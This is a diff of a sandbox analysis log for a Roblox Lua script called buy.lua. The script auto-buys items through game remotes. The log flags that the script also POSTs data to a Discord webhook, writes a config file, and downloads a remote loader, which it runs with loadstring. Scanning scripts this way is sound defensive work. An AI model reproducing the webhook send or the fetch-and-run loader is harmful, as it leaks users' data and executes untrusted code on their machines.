@@ -1,4 +1,4 @@
--- Rove env log: buy.lua, sandbox, offline sandbox, network off (answered 200), 2026-12-29 05:00 UTC
+-- Rove env log: buy.lua, sandbox, offline, network off (answered 200), 2026-12-29 05:00 UTC
 do return end -- Rove: this file is a log; delete this line to run it
 -- Script buy.lua: 2.0 KB, sha256 ab12cd34ef56. 16 events, 2 threads, 3.2 s, ended: script finished.
 -- Flags: !! webhook x1 (Discord webhook), !! remote code x1 (Runs remote code), !! file write x1 (Writes files), remote x3 (Fires remotes)
@@ -7,15 +7,14 @@ do return end -- Rove: this file is a log; delete this line to run it
 local Players = game:GetService("Players") -- L1
 local LocalPlayer = Players.LocalPlayer -- L2
 -- L3 identity reads Players.LocalPlayer.Name --> "Builderman"
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local Buy = ReplicatedStorage.Remotes.Buy -- RemoteEvent
-Buy:FireServer("Sword", 1) -- L5 remote; RemoteEvent; sandbox: not sent
-Buy:FireServer("Shield", 2) -- L5 remote; RemoteEvent; sandbox: not sent
+local Buy = game:GetService("ReplicatedStorage").Remotes.Buy -- RemoteEvent
+Buy:FireServer("Sword", 1) -- L5 remote; sandbox: not sent
+Buy:FireServer("Shield", 2) -- L5 remote; sandbox: not sent
 request({Url = "https://discord.com/api/webhooks/123/abc", Method = "POST", Body = "<rove:body 412 B sha256:9f86d081884c>"}) -- L8 !! webhook, http; POST https://discord.com/api/webhooks/123/abc, sandbox: not sent, answered 200, reply 0 B; --> table (2 entries)
 writefile("config.json", "{\"autoBuy\":true,\"items\":[" --[[ cut: 2.1 KB in all, sha256:77aa88bb99cc ]]) -- L9 !! file write
 task.spawn(function() -- L42 thread 2
 	task.wait(1) -- L43 --> 1; waited 1.0 s
-	Buy:FireServer("Potion", 3) -- L44 remote; RemoteEvent
+	Buy:FireServer("Potion", 3) -- L44 remote
 end)
 local body = game:HttpGet("https://raw.githubusercontent.com/x/hub/main/loader.lua") -- L50 http
 local chunk1 = loadstring(body) -- L50 !! remote code; chunk 1: 11.2 KB sha256:ab12cd34ef56 from https://raw.githubusercontent.com/x/hub/main/loader.lua
